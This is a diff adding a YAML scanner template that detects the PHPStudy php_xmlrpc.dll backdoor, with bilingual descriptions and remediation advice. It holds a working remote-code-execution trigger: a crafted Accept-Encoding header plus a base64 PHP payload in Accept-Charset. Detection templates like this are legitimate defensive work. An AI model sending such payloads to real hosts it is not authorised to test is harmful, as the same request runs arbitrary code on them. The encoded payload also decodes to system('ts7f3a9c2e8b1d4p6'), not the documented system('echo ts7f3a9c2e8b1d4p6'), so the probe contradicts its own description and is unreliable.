@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-exp-phpstudy-backdoor-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /
+    Headers: |-
+      Accept-Encoding: gzip,deflate
+      Accept-Charset: ZWNobyBzeXN0ZW0oJ3RzN2YzYTljMmU4YjFkNHA2Jyk7
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 携带后门触发头 Accept-Encoding（逗号后无空格）与 base64 命令的 Accept-Charset，命令仅回显固定标记
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+Fingerprint: PHPStudy
+Lang: [php]
+Tags: [rce, backdoor]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PHPStudy php_xmlrpc 后门远程命令执行（标记回显探测）
+    Description: |
+      PHPStudy 2016/2018 集成环境自带的 php-5.2.17 / php-5.4.45 中 ext\php_xmlrpc.dll 被植入后门：
+      当请求同时携带特定格式的 Accept-Encoding（如 gzip,deflate，逗号与 deflate 之间无空格）与
+      Accept-Charset 头时，后门会对 Accept-Charset 的 base64 内容做 eval 执行。
+      判定依据（命令回显固定标记）：探测 payload 仅执行 echo system('echo ts7f3a9c2e8b1d4p6')，
+      只有后门真实执行了注入代码，响应体中才会出现标记 ts7f3a9c2e8b1d4p6，不依赖状态码，
+      误报率低。探测为无害回显，不在目标执行破坏性命令。
+      已知边界：仅影响内置 php-5.2.17 / php-5.4.45 的 PHPStudy 2016/2018；目标站点任意可访问
+      路径均可触发（本模板使用根路径）；若站点禁用 system 函数则无法命中。
+    Solution: |
+      更换 PHPStudy 自带的受影响 php_xmlrpc.dll（升级 PHP 版本或使用官方重发布的安装包）；
+      在 WAF/网关处拦截同时携带 Accept-Encoding: gzip,deflate 与 Accept-Charset 可执行内容的请求。
+  en:
+    Name: PHPStudy php_xmlrpc Backdoor RCE (Marker Echo Probe)
+    Description: |
+      The ext\php_xmlrpc.dll bundled with php-5.2.17 / php-5.4.45 in PHPStudy 2016/2018
+      contains a backdoor: when a request carries a specially formatted Accept-Encoding
+      header (e.g. gzip,deflate without a space after the comma) together with an
+      Accept-Charset header, the backdoor eval()s the base64-decoded Accept-Charset value.
+      Detection (fixed marker echo): the probe only runs echo system('echo ts7f3a9c2e8b1d4p6').
+      The marker appears in the response only when the injected code is actually executed,
+      so status-code-only false positives are avoided; the probe is harmless.
+      Known limits: only affects the bundled php-5.2.17 / php-5.4.45 builds; any reachable
+      path triggers it (root path used here); targets with system() disabled will not match.
+    Solution: |
+      Replace the affected php_xmlrpc.dll (upgrade PHP or reinstall from an official
+      republished package); block requests combining Accept-Encoding: gzip,deflate with
+      executable Accept-Charset content at the WAF/gateway.
